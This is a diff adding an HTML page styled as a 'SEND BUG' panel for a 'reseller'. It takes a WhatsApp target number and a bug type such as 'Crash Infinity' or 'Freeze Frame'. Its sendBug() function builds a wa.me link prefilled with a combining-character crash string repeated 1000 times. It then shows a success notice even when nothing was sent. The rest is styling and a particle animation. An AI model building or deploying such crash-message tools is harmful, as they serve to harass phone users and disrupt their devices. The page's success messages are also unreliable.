@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Neon UI Particle Red & Blue</title>
+<style>
+  body {
+    margin: 0;
+    font-family: Arial, sans-serif;
+    overflow: hidden;
+    background: #0f0b1a;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 20px;
+    height: 100vh;
+    position: relative;
+    color: #ede7f7;
+  }
+  canvas {
+    position: absolute;
+    top: 0;
+    left: 0;
+    z-index: 0;
+  }
+  .avatar, .card {
+    position: relative;
+    z-index: 1;
+  }
+  .avatar {
+    width: 100px;
+    height: 100px;
+    border-radius: 50%;
+    border: 3px solid #ff0000;
+    margin-bottom: 20px;
+    object-fit: cover;
+  }
+  .card {
+    background: rgba(11,7,16,0.85);
+    border-radius: 20px;
+    padding: 20px;
+    width: 90%;
+    max-width: 400px;
+    margin-bottom: 20px;
+  }
+  .card.red {
+    border: 2px solid #ff0000;
+    box-shadow: 0 0 12px #ff000055, 0 0 24px #ff0000aa;
+  }
+  .card.blue {
+    border: 2px solid #00aaff;
+    box-shadow: 0 0 12px #00aaff55, 0 0 24px #00aaffaa;
+  }
+  .profile {
+    text-align: center;
+  }
+  .profile h2 { margin:0; font-size:22px; color:#ff0000; }
+  .profile p { margin:6px 0 0; font-size:12px; color:#d5cfe8; }
+  label { display:block; margin-top:12px; color:#00aaff; text-align:center; }
+  
+  /* Input & Select Kotak Sama Panjang */
+  input, select {
+    width: calc(100% - 24px); /* sama panjang, dikurangi padding */
+    padding: 12px;
+    border-radius: 12px;
+    border: 1px solid #555;
+    background: #0b0710;
+    color: #ede7f7;
+    font-size: 14px;
+    display: block;
+    margin: 6px auto 0 auto;
+    box-sizing: border-box;
+  }
+
+  .btn {
+    width:100%; max-width:280px; padding:14px; margin:18px auto 0;
+    border:none; border-radius:20px; background:#ff0000; color:#fff;
+    font-size:16px; font-weight:bold; cursor:pointer;
+    box-shadow:0 0 12px #ff0000aa; display:block; text-shadow:0 0 5px #ff0000;
+    transition: all 0.2s ease;
+  }
+  .btn:hover {
+    box-shadow: 0 0 20px #ff0000cc, 0 0 40px #ff0000aa;
+    opacity:0.9;
+  }
+  /* Floating Notification */
+  #notification {
+    position: fixed;
+    top:50%; left:50%;
+    transform: translate(-50%, -50%);
+    background: rgba(11,7,16,0.95);
+    padding:20px 30px;
+    border-radius:20px;
+    text-align:center;
+    z-index: 999;
+    display:none;
+    box-shadow: 0 0 20px #00ff00aa, 0 0 40px #00ff00bb;
+    color:#00ff00;
+    font-weight:bold;
+    animation: pop 0.3s ease-out;
+  }
+  #notification p { color:#d5cfe8; font-size:14px; margin:8px 0 0; font-weight:normal; }
+
+  @keyframes pop {
+    0% { transform: translate(-50%, -50%) scale(0.5); opacity:0; }
+    100% { transform: translate(-50%, -50%) scale(1); opacity:1; }
+  }
+</style>
+</head>
+<body>
+
+<canvas id="bgCanvas"></canvas>
+
+<img src="avatar.png" alt="Avatar" class="avatar">
+
+<div class="card red">
+  <div class="profile">
+    <h2>Shadow</h2>
+    <p>Role: RESELLER · Exp: 2053-01-11</p>
+  </div>
+</div>
+
+<div class="card blue">
+  <label for="target">Target Number</label>
+  <input type="text" id="target" placeholder="628xxxxxxx">
+
+  <label for="bug">Select Bug</label>
+  <select id="bug">
+    <option>Crash Infinity</option>
+    <option>Spam 100x</option>
+    <option>Freeze Frame</option>
+  </select>
+
+  <button class="btn" onclick="sendBug()">☠️ SEND BUG</button>
+</div>
+
+<!-- Floating Notification -->
+<div id="notification">
+  <div>✅ BERHASIL</div>
+  <p id="notifDetail"></p>
+</div>
+
+<script>
+// Send Bug Function
+function sendBug() {
+  const number = document.getElementById("target").value;
+  const bug = document.getElementById("bug").value;
+  const notif = document.getElementById("notification");
+  const detail = document.getElementById("notifDetail");
+
+  if(!number){
+    alert("Masukkan target number dulu!");
+    return;
+  }
+
+  let message = "";
+  if(bug === "Crash Infinity"){
+    const text = "G̸͟͞•H̸͟͞•O̸͟͞•S̸͟͞•T̸͟͞•N̸͟͞•A̸͟͞•M̸͟͞•E̸͟͞•W̸͟͞•A̸͟͞•S̸͟͞•H̸͟͞•E̸͟͞•R̸͟͞•G̸͟͞•H̸͟͞";
+    message = text.repeat(1000); // ulang 1000x
+  } else {
+    message = `Bug: ${bug}`;
+  }
+
+  const waLink = `https://wa.me/${number}?text=${encodeURIComponent(message)}`;
+  window.open(waLink, "_blank");
+
+  detail.textContent = `Berhasil mengirim bug '${bug}' ke nomor ${number}`;
+  notif.style.display = "block";
+
+  setTimeout(()=>{ notif.style.display="none"; }, 5000);
+}
+
+// Particle Background Red & Blue
+const canvas = document.getElementById('bgCanvas');
+const ctx = canvas.getContext('2d');
+let width = canvas.width = window.innerWidth;
+let height = canvas.height = window.innerHeight;
+
+const particlesRed = [];
+const particlesBlue = [];
+const particleCount = 50;
+const maxDistance = 120;
+
+class Particle {
+  constructor(color){
+    this.x = Math.random()*width;
+    this.y = Math.random()*height;
+    this.vx = (Math.random()-0.5)*0.5;
+    this.vy = (Math.random()-0.5)*0.5;
+    this.radius = 2+Math.random()*2;
+    this.color = color;
+  }
+  update(){
+    this.x += this.vx;
+    this.y += this.vy;
+    if(this.x<0||this.x>width) this.vx*=-1;
+    if(this.y<0||this.y>height) this.vy*=-1;
+  }
+  draw(){
+    ctx.beginPath();
+    ctx.arc(this.x,this.y,this.radius,0,Math.PI*2);
+    ctx.fillStyle = this.color;
+    ctx.fill();
+  }
+}
+
+for(let i=0;i<particleCount;i++){
+  particlesRed.push(new Particle('rgba(255,0,0,0.8)'));
+  particlesBlue.push(new Particle('rgba(0,170,255,0.8)'));
+}
+
+function connectParticles(arr){
+  for(let i=0;i<arr.length;i++){
+    for(let j=i+1;j<arr.length;j++){
+      const dx = arr[i].x-arr[j].x;
+      const dy = arr[i].y-arr[j].y;
+      const dist = Math.sqrt(dx*dx + dy*dy);
+      if(dist<maxDistance){
+        ctx.beginPath();
+        ctx.strokeStyle = arr[i].color.replace('0.8', (1 - dist/maxDistance).toFixed(2));
+        ctx.lineWidth = 1;
+        ctx.moveTo(arr[i].x, arr[i].y);
+        ctx.lineTo(arr[j].x, arr[j].y);
+        ctx.stroke();
+      }
+    }
+  }
+}
+
+function animate(){
+  ctx.clearRect(0,0,width,height);
+  [particlesRed, particlesBlue].forEach(group=>{
+    group.forEach(p=>{p.update(); p.draw();});
+    connectParticles(group);
+  });
+  requestAnimationFrame(animate);
+}
+
+animate();
+
+window.addEventListener('resize', ()=>{
+  width=canvas.width=window.innerWidth;
+  height=canvas.height=window.innerHeight;
+});
+</script>
+
+</body>
+</html>
